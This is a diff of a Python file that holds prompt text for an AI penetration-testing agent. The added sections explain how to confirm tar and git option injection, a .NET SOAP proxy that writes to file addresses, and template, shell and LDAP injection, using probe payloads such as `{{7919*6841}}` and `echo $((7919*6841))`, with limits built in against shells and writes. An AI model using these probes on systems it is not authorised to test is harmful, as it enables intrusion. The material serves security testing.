+  the files it packs to a shell, which runs them. A tar that unpacks answers `Cannot exec`: not shown.
+
+git with an ssh address (`git@`, `ssh://`) runs the value on that OTHER machine: never. With http, or when
+you do not know where the repository is: do not send it.
+
+1. Send it, URL-encoded like any value. Add no space, `>`, `&` or `;` to it: a value that is cut behind a `>`
+   writes a file. The product in the answer proves that a command can run. No product: "not shown", never
+   "not possible".
+2. Control: the option misspelled (`--upload-pakc=`, `--use-compress-progrom=`) must be refused, without
+   the product.
+No second command, no file, no shell, no option that sends data away. Other programs: name the option,
+do not try it. Record `exploit_success` with the product, the option and the control.
+Shown, not shown or another program: go on with **The end** of the section above. The switch is on here, so
+the last words are "a shell: not opened, this skill stops at the product".
+"""
+
+
+RCE_SOAP_CLIENT_PROXY = r"""
+## SOAP CLIENT WITH A CHOSEN ADDRESS (.NET Framework)
+
+A .NET Framework application calls a web service through a generated proxy class. When the user can set
+the address, the class also takes `file://` and WRITES the request body there, over a file that exists.
+
+**Signals.** .NET (`.aspx`, `.asmx`, `System.Web` in an error) and a field for the address of a web
+service. Use only a button that TESTS the address and does not save it. A form that saves it breaks the
+connector: send nothing, record a lead.
+
+**Proof without a write.** Three requests, one for each address, nothing else changes. RANDOM is
+10 new random letters: no such folder exists and .NET creates none, so nothing is written.
+1. A style sheet of the target that your own GET gets with 200. The class sends a POST: `The request failed
+   with HTTP status 405`, or `Client found response content type of '...', but expected 'text/xml'`. A
+   status that your GET gets too is no sign: classes that only read say the same. Then reload the page:
+   if the old address is gone, put it back and stop.
+2. `file:///RANDOM/x`: `Could not find a part of the path 'C:\RANDOM\x'` (`/RANDOM/x` on Mono).
+3. Control, an unknown scheme: `zzz:///RANDOM/x` must get another error.
+
+- 1 and 2, and 3 differs: confirmed.
+- 2 without 1: the application only READS the address: `path_traversal` or `ssrf`, not this.
+- 1 without 2: the application checks the address.
+- One general error for all, or only a WSDL address is taken: a lead.
+
+**Exactly three slashes and no drive letter.** Two or four slashes name another machine, and the server
+would log in to it; with `C:` a Linux server creates a file. **Never** a folder that exists, not even
+once: the file is overwritten BEFORE the error comes.
+
+**Record once**, by its own standard: `vulnerability_confirmed`, weakness `path_traversal`, CWE-73,
+confidence 80, the three answers, and "write not done, code execution not tested; code that itself reads
+`file:` answers alike". 5 requests.
+
+**The end** above holds here too, whatever the switch: no step of this prompt writes through this class,
+and that is the reason for "a shell: not tested".
+"""
+
 
 RCE_ROUTE_EXPOSURE_CONSOLES = _escape("""
 ## DEBUG CONSOLES AND ENDPOINTS RECON FOUND
@@ -1345,3 +1605,56 @@ still pending.
 3. Record the counts against the finding's id (`vulnerability_confirmed`); a
    credential is a separate `credential_found` with NO ids and no value.
 """
+
+
+# Recon's injection point leads (INJECTION_POINT_SCAN_ENABLED only). PLAIN: never .format()ted.
+from .injection_point_shared import (  # noqa: E402
+    READING_THE_LEADS as _READING_THE_LEADS,
+    RECORD_CONTRACT as _LEAD_RECORD_CONTRACT,
+    breaks_section as _breaks_section,
+    lead_query as _lead_query,
+)
+
+RCE_INJECTION_POINT_LEADS = """
+## INJECTION LEADS (recon found fields that reach a template, a shell or a directory)
+
+Recon's injection point scan sent a few harmless values to every known field and wrote a lead
+(`source='injection_point_scan'`, `needs_agent_confirmation=true`, severity info) for each one
+that reacted. Your job is to prove or reject those of the classes below.
+
+**R0. When this applies.** Run query_graph for
+`MATCH (v:Vulnerability {source:'injection_point_scan'}) WHERE v.injection_class IN ['template_injection','query_injection','ldap_injection'] RETURN count(v)`.
+If there are none, say "recon's injection point scan has not run or found no such lead" and
+continue with the workflow above. Never reuse a count from an earlier turn.
+
+**R1. Pull the leads. They come BEFORE Step 2.**
+""" + _lead_query(["template_injection", "query_injection", "ldap_injection"]) + _READING_THE_LEADS + """
+### R2. Which of them are yours
+
+- `template_injection`: yours only while the `template_injection` skill is off. When you can
+  switch to that skill, leave these leads to it.
+- `query_injection`: recon could not tell which engine reacts. Yours when the page looks like it
+  runs a program (ping, lookup, convert, export, archive). A page that lists or searches data
+  belongs to `sql_injection`: leave it to that skill while it is on.
+- `ldap_injection`: yours only while `sql_injection` is off.
+
+### R3. Proof standard
+
+Send the request the page itself sends: same method, same other fields, only this field changed.
+These proofs run no command of the operator's choosing, open no shell and need no listener.
+
+| `class` | Proof |
+| --- | --- |
+| `template_injection` | NEW arithmetic, twice: put a multiplication of two numbers you pick in the wrapper of `payload` (for example `{{7919*6841}}`) and find the product in the answer, not the expression. Then name the engine: one expression only it answers, or its own error text. Code execution is NOT needed and not part of this proof |
+| `query_injection` that is a shell | The product of two new numbers, computed by the shell: close the value as `payload` does and add `echo $((7919*6841))`. The product in the page is the proof |
+| `ldap_injection` | A search by first letters that narrows: `a*` matches, `ab*` matches, `aq*` does not. At most 3 letters |
+
+**Never a proof, however often it repeats:** an error page or a 500, a slow answer, a different
+length, the expression printed back unchanged. A product the browser computed is a script in the
+page, not a template on the server: read the raw answer with curl.
+
+### R4. Record, then verify
+""" + _LEAD_RECORD_CONTRACT + """
+Use `weakness: "ssti"` for a template, `"cmdi"` for a shell and `"other"` for LDAP. The proof ends
+the lead. Anything beyond it follows this skill's own workflow, phases and settings above.
+""" + _breaks_section(["template_error", "directory_error"])
